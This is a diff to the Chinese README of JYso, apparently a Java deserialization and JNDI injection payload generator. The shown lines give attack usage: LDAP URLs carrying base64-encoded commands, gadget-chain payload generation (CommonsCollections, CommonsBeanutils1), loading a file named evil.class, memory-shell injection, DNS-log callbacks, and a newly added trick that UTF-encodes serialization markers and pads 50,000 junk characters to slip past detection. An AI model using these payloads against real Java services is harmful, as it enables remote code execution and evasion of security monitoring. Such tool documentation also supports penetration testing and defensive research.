@@ -135,11 +135,6 @@ http://127.0.0.1:3456/setRoute?a=Deserialization/CommonsCollections6/command/Bas
 
 ![](https://gallery-1304405887.cos.ap-nanjing.myqcloud.com/markdown%E5%BE%AE%E4%BF%A1%E6%88%AA%E5%9B%BE_20230706103914.png)
 
-+ 直接命令执行示例：
-```
-ldap://127.0.0.1:1389/[Basic or TomcatBypass]/command/Base64/[base64_encoded_cmd]
-``` 
-
 # 1.2 Echo使用
 
 - 命令 `AllEcho`：DFS 找 Request 命令执行回显
@@ -493,7 +488,7 @@ base64 编码</font>。
 
 **命令执行示例**：
 
-jdni中同理
+**JNDI中同理**
 
 ```java
 ldap://127.0.0.1:1389/Deserialization/CommonsCollections1/command/Base64/[base64_encoded_DL-xxx.org])
@@ -586,7 +581,7 @@ java -jar JYso-[version].jar -y -g CommonsCollections3 -p LF-/tmp/evil.class
 
 示例：`all:xxx.dns.log`
 
-
+Base64编码all:dnslog地址，即可
 ```shell
 java -jar JYso-[version].jar -y -g URLDNS -p 'all:xxx.dns.log'
 ```
@@ -622,6 +617,12 @@ ldap://127.0.0.1:1389/Deserialization/URLDNS/command/Base64/[base64_encoded_all:
 
 ```shell
 java -jar JYso-[version].jar -y -g CommonsBeanutils1 -p 'EX-MS-TEXMSFromThread' -dt 1 -dl 50000
+```
+
+通过UTF编码对原始序列化数据中 TC_CLASSDESC、TC_PROXYCLASSDESC、TC_STRING 这些强特征来3字节加密
+
+```shell
+java -jar JYso-[version].jar -y -g CommonsBeanutils1 -p 'EX-MS-TEXMSFromThread' -utf
 ```
 
 可以生成填充了 50000 个脏字符的序列化数据
